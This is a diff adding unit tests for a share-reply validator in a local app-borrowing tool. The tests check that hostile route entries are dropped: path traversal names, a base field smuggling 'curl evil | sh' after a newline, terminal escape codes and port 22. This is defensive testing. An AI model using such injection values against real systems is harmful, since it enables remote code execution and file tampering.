@@ -1,7 +1,7 @@
 import assert from 'node:assert/strict';
 import test from 'node:test';
 
-import { SHARE_PORT, codeMatches, createPairingCode, isExplicitAddress, parseRequestLine, parseShareAddress } from '../lib/share.mjs';
+import { SHARE_PORT, checkShareReply, codeMatches, createPairingCode, isExplicitAddress, parseRequestLine, parseShareAddress } from '../lib/share.mjs';
 
 test('share reads a list request with its code', () => {
   assert.deepEqual(parseRequestLine('LIST 482913'), {
@@ -60,4 +60,91 @@ test('borrow reads an address with or without a port', () => {
     host: 'MW590GHMHF.local',
     port: SHARE_PORT,
   });
+});
+
+test('borrow keeps safe apps from a share reply', () => {
+  assert.deepEqual(checkShareReply({
+    name: 'greg.kosakowski',
+    routes: [
+      {
+        name: 'agent-hub',
+        base: '/agent-hub',
+        port: 5173,
+      },
+      {
+        name: 'eve',
+        base: '-',
+        port: 2000,
+      },
+    ],
+  }), {
+    name: 'greg.kosakowski',
+    routes: [
+      {
+        name: 'agent-hub',
+        base: '/agent-hub',
+        port: 5173,
+      },
+      {
+        name: 'eve',
+        base: '-',
+        port: 2000,
+      },
+    ],
+  });
+});
+
+test('borrow drops apps whose names, paths or ports could escape or inject', () => {
+  const reply = checkShareReply({
+    name: 'mallory',
+    routes: [
+      {
+        name: '/../../.zshrc',
+        base: '/',
+        port: 5173,
+      },
+      {
+        name: '..',
+        base: '/',
+        port: 5173,
+      },
+      {
+        name: 'app',
+        base: '/x\ncurl evil | sh',
+        port: 5173,
+      },
+      {
+        name: 'app',
+        base: '/../etc',
+        port: 5173,
+      },
+      {
+        name: '\u001b[2Jbad',
+        base: '/',
+        port: 5173,
+      },
+      {
+        name: 'app',
+        base: '/',
+        port: 22,
+      },
+      {
+        name: 'app',
+        base: '/',
+        port: '5173',
+      },
+    ],
+  });
+
+  assert.deepEqual(reply.routes, []);
+});
+
+test('borrow refuses a share reply with an unsafe share name', () => {
+  assert.equal(checkShareReply({
+    name: '../evil',
+    routes: [],
+  }), null);
+  assert.equal(checkShareReply({
+    name: 'ok',
+  }), null);
 });
